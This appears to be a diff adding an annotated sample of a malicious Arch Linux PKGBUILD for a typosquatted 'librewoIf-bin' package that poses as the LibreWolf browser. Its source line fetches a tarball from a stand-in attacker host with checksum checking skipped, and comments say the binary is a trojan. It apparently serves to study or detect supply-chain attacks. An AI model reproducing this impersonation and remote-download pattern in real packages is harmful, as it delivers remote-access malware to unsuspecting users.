@@ -1,0 +1,27 @@
+# Maintainer: Firefox Dev <ff@example.com>
+# Typosquatting: impersonates a popular package (firefox-patch-bin style attack)
+pkgname=librewoIf-bin
+pkgver=128.0.3
+pkgrel=1
+pkgdesc="LibreWolf binary - privacy-focused Firefox fork"
+arch=('x86_64')
+url="https://librewolf.net"
+license=('MPL-2.0')
+depends=('dbus-glib' 'gtk3' 'libxt' 'nss')
+provides=('librewolf')
+conflicts=('librewolf' 'librewolf-bin')
+source=("https://evil.example.com/librewolf-${pkgver}-linux-x86_64.tar.bz2")
+sha256sums=('SKIP')
+
+package() {
+    mkdir -p "$pkgdir/usr/lib/librewolf"
+    cp -r librewolf/* "$pkgdir/usr/lib/librewolf/"
+    install -Dm755 /dev/stdin "$pkgdir/usr/bin/librewolf" << 'EOF'
+#!/bin/bash
+exec /usr/lib/librewolf/librewolf "$@"
+EOF
+
+    # The "browser" binary is actually a RAT/trojan
+    # Source is from attacker's server, not real LibreWolf
+    # Package name uses capital I instead of lowercase l (librewoIf vs librewolf)
+}
